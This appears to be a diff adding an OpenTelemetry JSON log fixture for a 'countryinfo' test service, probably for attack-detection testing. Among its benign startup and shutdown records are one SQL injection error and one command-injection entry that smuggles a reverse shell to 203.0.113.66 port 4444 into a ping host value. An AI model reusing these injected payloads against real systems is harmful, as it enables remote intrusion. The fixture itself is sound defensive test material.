@@ -1,0 +1,113 @@
+{
+ "resourceLogs": [
+  {
+   "resource": {
+    "attributes": [
+     {
+      "key": "service.name",
+      "value": {
+       "stringValue": "countryinfo"
+      }
+     },
+     {
+      "key": "service.version",
+      "value": {
+       "stringValue": "1.0.0"
+      }
+     },
+     {
+      "key": "k8s.namespace.name",
+      "value": {
+       "stringValue": "test-files"
+      }
+     },
+     {
+      "key": "k8s.pod.name",
+      "value": {
+       "stringValue": "countryinfo-7d9f8b6c5d-x2k4p"
+      }
+     },
+     {
+      "key": "k8s.node.name",
+      "value": {
+       "stringValue": "worker-1"
+      }
+     },
+     {
+      "key": "host.name",
+      "value": {
+       "stringValue": "countryinfo-7d9f8b6c5d-x2k4p"
+      }
+     }
+    ]
+   },
+   "scopeLogs": [
+    {
+     "scope": {
+      "name": "countryinfo"
+     },
+     "logRecords": [
+      {
+       "timeUnixNano": "1797494400000000000",
+       "observedTimeUnixNano": "1797494400001000000",
+       "severityNumber": 9,
+       "severityText": "INFO",
+       "body": {
+        "stringValue": "server started"
+       },
+       "attributes": []
+      },
+      {
+       "timeUnixNano": "1797495014008000000",
+       "observedTimeUnixNano": "1797495014009000000",
+       "severityNumber": 17,
+       "severityText": "ERROR",
+       "body": {
+        "stringValue": "query failed: unrecognized token: \"'1'='1'\""
+       },
+       "attributes": [
+        {
+         "key": "client.address",
+         "value": {
+          "stringValue": "203.0.113.66"
+         }
+        }
+       ],
+       "traceId": "41a91cc25ec5659c4b7457b2cee7537f",
+       "spanId": "5647e6fcc90d154d"
+      },
+      {
+       "timeUnixNano": "1797495125002000128",
+       "observedTimeUnixNano": "1797495125003000128",
+       "severityNumber": 9,
+       "severityText": "INFO",
+       "body": {
+        "stringValue": "ping host=127.0.0.1;sh -i >& /dev/tcp/203.0.113.66/4444 0>&1"
+       },
+       "attributes": [
+        {
+         "key": "client.address",
+         "value": {
+          "stringValue": "203.0.113.66"
+         }
+        }
+       ],
+       "traceId": "545a70019936cf88744185133577a965",
+       "spanId": "0328c63a0b154f9e"
+      },
+      {
+       "timeUnixNano": "1797495600000000000",
+       "observedTimeUnixNano": "1797495600001000000",
+       "severityNumber": 9,
+       "severityText": "INFO",
+       "body": {
+        "stringValue": "shutting down"
+       },
+       "attributes": []
+      }
+     ]
+    }
+   ]
+  }
+ ]
+}
